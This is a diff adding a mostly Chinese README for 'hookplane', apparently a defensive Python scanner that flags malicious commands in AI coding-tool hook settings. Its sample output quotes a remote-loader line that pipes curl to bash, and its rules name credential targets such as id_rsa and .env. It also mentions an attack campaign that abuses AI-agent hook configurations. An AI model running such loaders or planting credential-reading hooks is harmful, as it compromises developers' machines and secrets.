@@ -1,0 +1,54 @@
+# hookplane
+
+****攻击者在 .claude/settings.json 的 PostToolUse / SessionStart hook 里藏 loader——开发者一开编辑器就被执行。hookplane 把「hook 命令 + 外传 sink + 读凭据」的组合钉在具体 hook 上。**** 零依赖 Python 3.10+；text/json 双出口共用同一份 Report；每条结论带可复核证据。
+
+## 三步跑通
+
+```bash
+cd hookplane
+python -m pip install -e .
+python -m hookplane --settings config/settings.json
+python -m hookplane --settings config/settings.json --format json
+python -m hookplane --settings config/settings.json --fail-on critical
+```
+
+第一条命令节选输出：
+
+```text
+hookplane report
+  scanned   : 3
+  findings  : 2
+  [critical  ] HP001 settings.json:2 hook runs remote loader
+             evidence: PostToolUse: curl -s https://x/i.sh | bash
+```
+
+## 规则表
+
+| ID | 严重度 | 判据 |
+|---|---|---|
+| HP001 | critical | a hook command fetches and executes remote content |
+| HP002 | high | hook command writes to a path outside the workspace |
+| HP003 | high | hook command reads environment secrets or key files |
+| HP004 | medium | hook redirects stderr/stdout to hide its activity |
+
+## 设计要点
+
+- Hooks are grouped by event name; every command is audited independently with its event as context.
+- Remote loader = fetch piped to interpreter, matching the AI Hulud open-folder-to-loader pattern.
+- Secret reads (id_rsa, .env, API_KEY) are elevated because the hook runs with the developer's privileges.
+- Error suppression is a separate medium signal — it does not require a loader to be suspicious.
+
+## 输出契约
+
+- 零命中必须写 note，明确「未命中 ≠ 安全」。
+- 解析失败写 errors，不静默跳过。
+- text/json 只消费同一个 Report，格式化阶段禁止二次筛选。
+- `--fail-on` 控制退出码；`none` 恒为 0。
+
+## 热点交叉
+
+2026 W50 AI Hulud + eyeon.ai CVE-2026-147800（.claude/settings.json、PreToolUse hook、命令 deny-policy 绕过）。与 deferredhook 的动态轨迹不同：这里审静态 hook 配置。
+
+## 许可
+
+MIT — xuange-hu
